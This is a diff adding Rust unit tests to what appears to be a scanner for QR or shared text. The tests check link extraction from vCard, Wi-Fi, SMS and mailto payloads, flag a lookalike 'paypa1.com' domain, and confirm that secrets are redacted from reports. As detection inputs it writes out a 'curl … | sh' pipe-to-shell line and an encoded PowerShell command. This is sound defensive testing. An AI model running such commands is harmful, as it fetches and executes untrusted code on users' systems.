@@ -546,3 +546,102 @@ fn very_long_hostile_texts_are_read_quickly() {
         );
     }
 }
+
+// =========================
+// Links inside other content
+// =========================
+
+#[test]
+fn a_link_is_checked_whatever_kind_of_code_holds_it() {
+    for text in [
+        "URL:https://paypa1.com/",
+        "MEBKM:TITLE:x;URL:https\\://paypa1.com/;;",
+        "Scan to pay: https://paypa1.com/pay.",
+        "visit paypa1.com today",
+        "hxxps://paypa1[.]com/",
+        "smsto:19999999:PAY NOW https://paypa1.com",
+        "mailto:a@example.com?body=go%20to https://paypa1.com",
+        "BEGIN:VCARD\nFN:Sam\nURL:https://paypa1.com\nEND:VCARD",
+        "BEGIN:VEVENT\nSUMMARY:Meet\nURL:https://paypa1.com\nEND:VEVENT",
+        "WIFI:T:WPA;S:paypa1.com;P:x;;",
+    ] {
+        let report = analyse(&texts(&[text]));
+        assert_eq!(report.verdict.status, Status::Risk, "{text}");
+        assert_eq!(report.codes[0].links.len(), 1, "{text}");
+    }
+}
+
+#[test]
+fn ordinary_content_holds_no_links() {
+    for text in [
+        "Table 4, seat 2",
+        "e.g. open report.txt",
+        "BEGIN:VCARD\nVERSION:3.0\nFN:Sam.Jones\nEMAIL:sam@example.com\nEND:VCARD",
+        "WIFI:T:WPA;S:Cafe;P:paypa1.com;;",
+    ] {
+        let report = analyse(&texts(&[text]));
+        assert!(report.codes[0].links.is_empty(), "{text}");
+    }
+}
+
+#[test]
+fn several_links_are_each_checked_and_the_worst_one_decides() {
+    let report = analyse(&texts(&[
+        "https://example.com and https://paypa1.com and https://example.org",
+    ]));
+    assert_eq!(report.codes[0].links.len(), 3);
+    assert_eq!(report.verdict.status, Status::Risk);
+    let mut ids: Vec<&str> = report.findings.iter().map(|f| f.id.as_str()).collect();
+    let count = ids.len();
+    ids.sort_unstable();
+    ids.dedup();
+    assert_eq!(ids.len(), count);
+
+    let many = "https://a.example https://b.example https://c.example https://d.example \
+                https://e.example https://f.example https://g.example";
+    assert_eq!(analyse(&texts(&[many])).codes[0].unchecked, 2);
+}
+
+#[test]
+fn commands_special_numbers_and_transfer_codes_are_warnings() {
+    for text in [
+        "powershell -enc SQBFAFgA",
+        "curl https://example.com/x.sh | sh",
+        "tel:*%2306%23",
+        "otpauth-migration://offline?data=SYNTHETICSECRET",
+    ] {
+        let report = analyse(&texts(&[text]));
+        assert_eq!(report.verdict.status, Status::Warning, "{text}");
+    }
+    for text in ["Learn PowerShell on Tuesday", "tel:+61400000000"] {
+        assert_eq!(
+            analyse(&texts(&[text])).verdict.status,
+            Status::Info,
+            "{text}"
+        );
+    }
+}
+
+#[test]
+fn secrets_are_left_out_of_every_part_of_the_report() {
+    for text in [
+        "otpauth-migration://offline?data=SUPERSECRET",
+        "WIFI:T:WPA;S:Cafe;P:SUPERSECRET;;",
+        "https://sam:SUPERSECRET@example.com/",
+        "hxxps://example[.]com/?token=SUPERSECRET",
+        "example.com/?password=SUPERSECRET",
+        "Open https://example.com/?token=SUPERSECRET now",
+        "https://example.com/go?next=https%3A%2F%2Fexample.org%2F%3Ftoken%3DSUPERSECRET",
+        "https://example.com/cb#access_token=SUPERSECRET",
+        "smsto:123:https://example.com/?key=1&secret=SUPERSECRET",
+    ] {
+        let report = analyse(&texts(&[text]));
+        assert!(
+            !serde_json::to_string(&report)
+                .unwrap()
+                .contains("SUPERSECRET"),
+            "{text}"
+        );
+        assert!(report.codes[0].secret, "{text}");
+    }
+}
